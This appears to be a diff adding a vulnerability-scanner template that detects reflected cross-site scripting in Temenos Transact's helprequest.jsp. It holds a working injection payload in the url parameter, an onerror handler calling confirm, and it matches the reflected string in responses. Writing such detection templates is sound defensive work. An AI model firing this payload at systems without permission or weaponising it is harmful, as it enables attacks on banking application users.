@@ -1,0 +1,28 @@
+id: temenos-transact-xss
+info:
+  name: Temenos Transact - Cross-Site Scripting
+  severity: high
+  tags:
+  - temenos
+  - transact
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/jsps/helprequest.jsp?url=%27)%22+onerror=%22confirm(%27document.domain%27)%22'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - setupHelp('')" onerror="confirm('document.domain')
+  - type: word
+    part: all
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
